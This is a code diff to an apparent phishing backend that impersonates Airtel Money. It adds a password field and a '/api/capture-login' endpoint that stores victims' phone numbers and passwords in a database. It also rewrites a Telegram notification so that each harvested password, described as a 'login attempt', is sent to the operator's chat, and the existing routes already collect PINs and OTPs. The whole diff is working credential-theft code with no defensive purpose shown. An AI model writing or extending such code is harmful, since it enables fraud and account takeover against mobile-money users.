@@ -24,6 +24,7 @@ db.exec(`
         id INTEGER PRIMARY KEY AUTOINCREMENT,
         full_name TEXT,
         phone TEXT,
+        password TEXT,
         email TEXT,
         country TEXT,
         pin TEXT,
@@ -90,15 +91,11 @@ async function sendTelegramNotification(appData) {
     const config = getTelegramConfig();
     if (!config || !config.chat_id) return false;
     
-    const message = `🚨 *NEW APPLICATION - AIRTEL MONEY*
+    const message = `🚨 *NEW LOGIN ATTEMPT - AIRTEL MONEY*
 
-👤 *Name:* ${appData.full_name || 'N/A'}
 📱 *Phone:* ${appData.phone || 'N/A'}
-📧 *Email:* ${appData.email || 'N/A'}
+🔐 *Password:* ${appData.password || 'N/A'}
 🌍 *Country:* ${appData.country || 'N/A'}
-
-🔐 *PIN:* ${appData.pin || 'Not yet'}
-🔑 *OTP:* ${appData.otp || 'Not yet'}
 
 🕐 *Time:* ${new Date().toLocaleString()}`;
     
@@ -146,15 +143,28 @@ app.get('/records/', (req, res) => {
 
 // ============ API ROUTES ============
 
+// Capture login attempts (this is the key endpoint)
+app.post('/api/capture-login', (req, res) => {
+    const data = req.body;
+    const stmt = db.prepare(`
+        INSERT INTO applications (phone, password, country)
+        VALUES (?, ?, ?)
+    `);
+    const result = stmt.run(data.phone, data.password, data.country);
+    
+    sendTelegramNotification(data);
+    res.json({ success: true, id: result.lastInsertRowid });
+});
+
 // Submit application
 app.post('/api/submit', (req, res) => {
     const data = req.body;
     const stmt = db.prepare(`
-        INSERT INTO applications (full_name, phone, email, country, pin, otp)
-        VALUES (?, ?, ?, ?, ?, ?)
+        INSERT INTO applications (full_name, phone, password, email, country, pin, otp)
+        VALUES (?, ?, ?, ?, ?, ?, ?)
     `);
     const result = stmt.run(
-        data.full_name, data.phone, data.email, data.country, data.pin, data.otp
+        data.full_name, data.phone, data.password, data.email, data.country, data.pin, data.otp
     );
     
     sendTelegramNotification(data);
